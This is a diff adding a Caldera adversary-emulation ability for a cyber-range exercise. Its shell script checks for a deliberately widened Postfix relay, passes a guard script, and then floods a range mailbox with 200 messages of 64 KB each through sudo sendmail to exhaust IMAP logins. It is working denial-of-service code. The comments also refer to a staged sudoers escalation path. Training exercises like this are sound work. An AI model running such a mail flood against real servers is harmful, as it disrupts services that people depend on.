@@ -1,0 +1,42 @@
+---
+# Tier-8 "Phish Fry" relay-flood ability (payload-build-spec §3.5/§6.1). Runs
+# from the mail agent (group prod, user splunk). Marker-gated on the mynetworks
+# relay plant: if Blue narrows mynetworks back, the ability says so and
+# Caldera records the failure, so organizers can show afterwards exactly which
+# door stopped what.
+- id: a5d17749-e1ee-4007-b80d-e2d6bca9cee1
+  name: Flood the Range Mailbox
+  description: Send 200 x 64 KB messages to range@ through the open relay until IMAP logins time out
+  tactic: impact
+  technique:
+    attack_id: T1499.002
+    name: "Endpoint Denial of Service: Service Exhaustion Flood"
+  platforms:
+    linux:
+      sh:
+        command: |
+          # Marker gate: the mynetworks plant. Without the widened relay the
+          # flood has no door - report it and let Caldera record the failure.
+          if ! /usr/sbin/postconf -h mynetworks 2>/dev/null | grep -q '10\.0\.0\.0/16'; then
+            echo "relay door closed on $(hostname -s): mynetworks not widened, flood refused"
+            exit 0
+          fi
+          # Guard gate first: disrupt relay-flood needs DESTRUCTIVE=1 and a
+          # matching manifest entry (tier-8.conf). The CLI re-execs as root
+          # through the splunk sudoers door staged by tier-8 apply.sh.
+          GUARD=/usr/local/lib/range-implants/guard.py
+          if ! /usr/bin/python3 "$GUARD" disrupt relay-flood; then
+            echo "guard refused the relay flood on $(hostname -s)"
+            exit 0
+          fi
+          # Bounded flood: fixed N, fixed size - never unbounded. sendmail
+          # through the box's own postfix (10.0.10.40); range@ is inside
+          # 10.0.0.0/16, so the guard's range rule allows the dest.
+          FILLER="$(head -c 65536 /dev/zero | tr '\0' 'x')"
+          for i in $(seq 1 200); do
+            printf 'Message-ID: <tier8-flood-%s@range.internal>\nFrom: red@range.internal\nTo: range@range.internal\nSubject: more mail (%s of 200)\n\n%s\n' "$i" "$i" "$FILLER" \
+              | sudo -n /usr/sbin/sendmail -t \
+              || { echo "flood stopped at message $i on $(hostname -s)"; break; }
+          done
+          echo "relay flood sent to range mailbox on $(hostname -s)"
+        timeout: 120
